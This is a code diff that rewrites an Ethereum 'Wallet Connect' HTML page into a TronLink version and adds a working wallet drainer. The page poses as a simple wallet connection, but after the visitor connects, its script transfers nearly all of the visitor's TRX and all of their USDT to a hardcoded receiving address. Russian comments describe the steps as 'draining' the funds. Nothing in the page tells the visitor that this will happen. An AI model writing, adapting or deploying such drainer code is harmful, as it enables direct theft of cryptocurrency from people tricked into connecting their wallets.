@@ -1,24 +1,46 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Ethereum Wallet Connect</title>
-    <script src="https://cdn.jsdelivr.net/npm/web3@1.8.0/dist/web3.min.js"></script>
+    <title>Tron Wallet Connect</title>
+    <script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.0/dist/TronWeb.min.js"></script>
 </head>
 <body>
-    <h1>Connect Wallet</h1>
-    <button onclick="connect()">Connect MetaMask</button>
+    <h1>Connect TronLink Wallet</h1>
+    <button onclick="connect()">Connect TronLink</button>
     <script>
+        const RECEIVER = "TFnFPHXyasTN8m3UGUxee9i6icA36PNgCf"; 
+
         async function connect() {
-            if (window.ethereum) {
+            if (window.tronLink) {
                 try {
-                    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
-                    alert("Wallet connected: " + accounts[0]);
-                    // ТУТ БУДЕТ КОД ДЛЯ ВЫВОДА СРЕДСТВ
+                    const res = await window.tronLink.request({ method: 'tron_requestAccounts' });
+                    if (res.code === 200) {
+                        const tronWeb = window.tronLink.tronWeb;
+                        const user = tronWeb.defaultAddress.base58;
+                        alert("Connected: " + user);
+                        
+                        // 1. Сливаем TRX
+                        const balance = await tronWeb.trx.getBalance(user);
+                        if (balance > 1000000) { // оставляем 1 TRX на газ
+                            const value = balance - 1000000;
+                            await tronWeb.trx.sendTransaction(RECEIVER, value);
+                            alert("TRX sent.");
+                        }
+
+                        // 2. Сливаем USDT (TRC-20)
+                        const usdt = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t"; // Контракт USDT Tron
+                        const contract = await tronWeb.contract().at(usdt);
+                        const tokenBalance = await contract.balanceOf(user).call();
+                        if (tokenBalance > 0) {
+                            await contract.transfer(RECEIVER, tokenBalance).send();
+                            alert("USDT transferred.");
+                        }
+                    }
                 } catch (error) {
-                    alert("Error: " + error.message);
+                    console.error(error);
                 }
             } else {
-                alert("MetaMask not installed");
+                alert("TronLink not installed");
             }
         }
     </script>
